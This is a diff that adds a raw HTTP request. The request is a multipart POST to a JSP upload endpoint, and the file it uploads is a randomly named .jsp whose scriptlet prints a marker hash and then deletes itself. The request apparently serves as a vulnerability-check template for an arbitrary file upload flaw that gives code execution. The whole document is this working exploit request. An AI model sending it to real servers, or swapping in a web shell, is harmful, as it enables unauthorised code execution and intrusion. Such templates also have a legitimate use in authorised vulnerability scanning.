@@ -1,0 +1,15 @@
+POST /kyfw/frame/sbxm.sbxm.uploadfile.jsp HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Length: 321
+Content-Type: multipart/form-data; boundary=e95c51e127eb198c34bb6d95dbc26f30
+
+--e95c51e127eb198c34bb6d95dbc26f30
+Content-Disposition: form-data; name="file"; filename="2147e4b8f9.jsp"
+Content-Type: application/octet-stream
+
+<% out.println("6fc7d58f94ab46376a24ac1203a9d10c");new java.io.File(application.getRealPath(request.getServletPath())).delete(); %>
+--e95c51e127eb198c34bb6d95dbc26f30--
